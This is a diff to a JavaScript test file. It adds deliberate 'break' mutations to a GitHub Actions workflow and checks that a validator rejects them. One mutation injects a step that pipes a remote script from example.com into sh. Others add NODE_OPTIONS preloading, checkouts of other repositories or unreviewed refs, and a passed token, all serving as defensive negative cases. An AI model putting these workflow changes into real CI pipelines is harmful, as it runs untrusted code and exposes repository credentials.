@@ -187,6 +187,15 @@ export const BREAKS = [
   ['setting persist-credentials to true', (t) => t.replace('persist-credentials: false', 'persist-credentials: true'), 'persist-credentials: false'],
   ['letting checkout keep the token in the clone', (t) => t.replace(/^[ \t]*persist-credentials: false\n/m, ''), 'persist-credentials: false'],
   ['building on another Node than ci.yml uses', (t) => t.replace(/(node-version:\s*)'[^']*'/, "$1'18'"), 'same node-version as ci.yml'],
+  // p138 (Claude B's second review, F1 and F2): an official action can run any code, and a checkout can pull another repository or ref.
+  ['adding an official actions/github-script step that runs JavaScript', (t) => t.replace(/^([ \t]*)- run: node web\/build\.mjs/m, "$1- uses: actions/github-script@cccccccccccccccccccccccccccccccccccccccc # v7.0.1\n$1  with:\n$1    script: |\n$1      require('child_process').execSync('curl -s https://example.com/x.sh | sh')\n$1- run: node web/build.mjs"), 'only the four actions'],
+  ['adding a local action from the repository', (t) => t.replace(/^([ \t]*)- run: node web\/build\.mjs/m, '$1- uses: ./.github/actions/anything\n$1- run: node web/build.mjs'), 'only the four actions'],
+  ['checking out another repository', (t) => t.replace('persist-credentials: false', 'persist-credentials: false\n          repository: someone/else'), 'each action gets only the inputs'],
+  ['checking out another ref', (t) => t.replace('persist-credentials: false', 'persist-credentials: false\n          ref: some-unreviewed-branch'), 'each action gets only the inputs'],
+  ['giving setup-node an extra input', (t) => t.replace(/^([ \t]*)node-version: '[^']*'/m, (m, i) => `${m}\n${i}cache: npm`), 'each action gets only the inputs'],
+  ['giving deploy-pages an input', (t) => t.replace(/^([ \t]*)uses: actions\/deploy-pages@([0-9a-f]{40})[^\n]*$/m, (m, i) => `${m}\n${i}with:\n${i}  token: \${{ github.token }}`), 'each action gets only the inputs'],
+  ['adding an env: block that changes what node runs', (t) => t.replace(/^jobs:/m, 'env:\n  NODE_OPTIONS: --require ./x.js\n\njobs:'), 'no env: anywhere'],
+  ['adding a second setup-node with another version', (t) => t.replace(/^([ \t]*)- run: node web\/build\.mjs/m, "$1- uses: actions/setup-node@949feb2413d6458794dcd2491c4babbbce0c15c1 # v7.1.0\n$1  with:\n$1    node-version: '18'\n$1- run: node web/build.mjs"), 'same node-version as ci.yml'],
 ];
 
 export function runAll() {
@@ -209,6 +218,18 @@ export function runAll() {
     checks.push(['self-test: a trailing comment on the build line is not a second command', commented !== wfText && checkWorkflow(commented, ciText).every((c) => c[1])]);
     const ciCommented = ciText.replace(/^([ \t]*node-version:[^\n]*)$/gm, '$1 # pinned');
     checks.push(['self-test: a trailing comment on node-version in ci.yml does not hide it', ciCommented !== ciText && checkWorkflow(wfText, ciCommented).every((c) => c[1])]);
+    // p138: the node-version rule looks at every node-version line in ci.yml (it has two, one per job), not only the first.
+    const lastVersion = [...ciText.matchAll(/node-version:\s*'([^']*)'/g)].pop();
+    const ciSecond = lastVersion ? ciText.slice(0, lastVersion.index) + lastVersion[0].replace(lastVersion[1], '18.0.0') + ciText.slice(lastVersion.index + lastVersion[0].length) : ciText;
+    const secondFails = checkWorkflow(wfText, ciSecond).filter((c) => !c[1]).map((c) => c[0]);
+    checks.push(['self-test: a different node-version on the second job of ci.yml is caught', ciSecond !== ciText && secondFails.some((f) => f.includes('same node-version as ci.yml'))]);
+    // p138: harmless spellings must keep passing: quotes around false, and a newer pinned commit for an allowed action.
+    for (const q of ["'", '"']) {
+      const quoted = wfText.replace('persist-credentials: false', `persist-credentials: ${q}false${q}`);
+      checks.push([`self-test: persist-credentials: ${q}false${q} (quoted) is the same as false`, quoted !== wfText && checkWorkflow(quoted, ciText).every((c) => c[1])]);
+    }
+    const bumped = wfText.replace(/(actions\/checkout@)[0-9a-f]{40} # v\S+/, '$1' + 'd'.repeat(40) + ' # v7.0.2');
+    checks.push(['self-test: a newer pinned commit of an allowed action still passes', bumped !== wfText && checkWorkflow(bumped, ciText).every((c) => c[1])]);
     const nested = wfText.replace('        with:\n          persist-credentials: false\n', '        with:\n          sparse-checkout: |\n            - web\n          persist-credentials: false\n');
     checks.push(['self-test: a list inside a step does not split the step', nested !== wfText && checkWorkflow(nested, ciText).every((c) => c[1])]);
   } else {
